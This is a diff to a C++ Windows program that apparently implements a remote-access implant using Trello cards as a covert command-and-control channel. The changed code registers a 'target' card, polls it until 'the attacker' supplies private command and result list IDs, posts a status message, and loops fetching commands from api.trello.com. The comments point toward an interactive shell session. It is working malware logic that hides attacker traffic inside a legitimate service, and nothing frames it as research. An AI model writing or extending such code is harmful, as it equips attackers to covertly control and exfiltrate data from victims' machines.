@@ -297,53 +297,63 @@ int main() {
     // myCardId now contains the Trello card ID of this target's registration card.
     std::cout << "[+] Registration card posted: " << myCardId << std::endl;
 
-    // 3. Wait for the attacker’s response
     std::string cmdListId, resListId;
     bool gotLists = false;
+
     while (!gotLists) {
-        // Poll the registration inbox (RESULTS_LIST_ID)
-        std::string listPath = "/1/lists/" + RESULTS_LIST_ID + "/cards?filter=open";
-        std::wstring wListPath = BuildPath(listPath);
-        std::wcout << L"List Path: " << wListPath << std::endl;
-        std::string cardsJson = HttpGet(L"api.trello.com", wListPath.c_str());
-        std::wcout << L"List Path: " << wListPath << std::endl;
-        if (cardsJson.empty()) {
-            Sleep(5000);
-            continue;
-        }
-        Sleep(5000);
+        // Fetch ONLY our registration card (by its ID) to see if description is updated
+        std::string cardPath = "/1/cards/" + myCardId + "?key=" + API_KEY + "&token=" + TOKEN;
+        std::wstring wCardPath(cardPath.begin(), cardPath.end());
+        std::string cardJson = HttpGet(L"api.trello.com", wCardPath.c_str());
 
-        auto cardIds   = JsonExtractArrayStrings(cardsJson, "id");
-        auto cardNames = JsonExtractArrayStrings(cardsJson, "name");
-        auto cardDescs = JsonExtractArrayStrings(cardsJson, "desc");
+        if (!cardJson.empty()) {
+            // Extract the "desc" field from the card JSON
+            std::string desc = JsonExtractString(cardJson, "desc");
+            std::cout << "Description: " << desc << std::endl;
+            // Check if it contains our list IDs
+            size_t p1 = desc.find("\"cmdListId\":\"");
+            size_t p2 = desc.find("\"resListId\":\"");
+            if (p1 != std::string::npos && p2 != std::string::npos) {
+                p1 += 13;                           // skip "cmdListId":"
+                size_t e1 = desc.find("\"", p1);
+                cmdListId = desc.substr(p1, e1 - p1);
+                std::cout << "Command card ID: " << cmdListId << std::endl;
 
-        for (size_t i = 0; i < cardIds.size(); ++i) {
-            // Look for response card: "!response <ourCardId>"
-            std::string expectedName = "!response " + myCardId;
-            if (cardNames[i] == expectedName) {
-                // Parse the description to get list IDs
-                std::string desc = cardDescs[i];
-                // Simple extraction (assumes JSON object with cmdListId and resListId)
-                size_t p1 = desc.find("\"cmdListId\":\"");
-                size_t p2 = desc.find("\"resListId\":\"");
-                if (p1 != std::string::npos && p2 != std::string::npos) {
-                    p1 += 13;
-                    size_t e1 = desc.find("\"", p1);
-                    cmdListId = desc.substr(p1, e1 - p1);
-                    p2 += 13;
-                    size_t e2 = desc.find("\"", p2);
-                    resListId = desc.substr(p2, e2 - p2);
+                p2 += 13;                           // skip "resListId":"
+                size_t e2 = desc.find("\"", p2);
+                resListId = desc.substr(p2, e2 - p2);
+                std::cout << "Result card ID: " << resListId << std::endl;
 
-                    // Delete both the response and our original registration card
-                    DeleteCommandCard(cardIds[i]);      // response card
-                    DeleteCommandCard(myCardId);        // our own registration card
-
-                    gotLists = true;
-                }
-                break;
+                gotLists = true;
+                std::cout << "[+] Received private lists: CMD=" << cmdListId << " RES=" << resListId << std::endl;
             }
         }
+
+        if (!gotLists) {
+            std::cout << "[*] Waiting for attacker to provision lists...\n";
+            Sleep(5000);   // check every 5 seconds
+        }
     }
+
+    // ------------------------------------------------------------
+    // Post a status message to our new result list
+    // ------------------------------------------------------------
+    PostResults("status", "Target has started polling on the Command list", resListId);
+
+    // ------------------------------------------------------------
+    // Main command polling loop (using private command list)
+    // ------------------------------------------------------------
+    while (true) {
+        std::cout << "[*] Polling for commands on private list...\n";
+        std::string listPath = "/1/lists/" + cmdListId + "/cards?filter=open";
+        std::wstring wListPath = BuildPath(listPath);
+        std::string cardsJson = HttpGet(L"api.trello.com", wListPath.c_str());
+        if (cardsJson.empty()) {
+            std::this_thread::sleep_for(std::chrono::seconds(5));
+            continue;
+        }
+    }
+
     // Now we have cmdListId and resListId, we can start the interactive shell session
 
     while (false) {  // Change to true for persistent polling
